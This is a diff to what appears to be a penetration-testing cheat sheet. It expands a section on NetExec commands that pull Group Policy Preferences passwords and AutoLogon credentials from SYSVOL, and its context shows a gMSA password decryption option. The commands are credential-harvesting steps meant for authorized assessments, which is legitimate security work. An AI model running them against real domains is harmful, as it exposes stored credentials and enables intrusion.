@@ -477,14 +477,19 @@ nxc ldap <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' \
   --gmsa-decrypt-lsa '<GMSA_ACCOUNT>'
 ```
 
-### Group Policy Preferences
+### GPP Passwords and AutoLogin
 
 Microsoft patched the GPP credential issue in 2014, but upgraded environments may still contain legacy XML in SYSVOL.
 
 ```bash
+# Encrypted passwords in GPP XML files
 nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M gpp_password
+
+# AutoLogon credentials stored through GPP
 nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -M gpp_autologin
 ```
+
+Both modules only need standard domain user credentials and are worth running on every internal assessment.
 
 ### Cloud Credentials
 
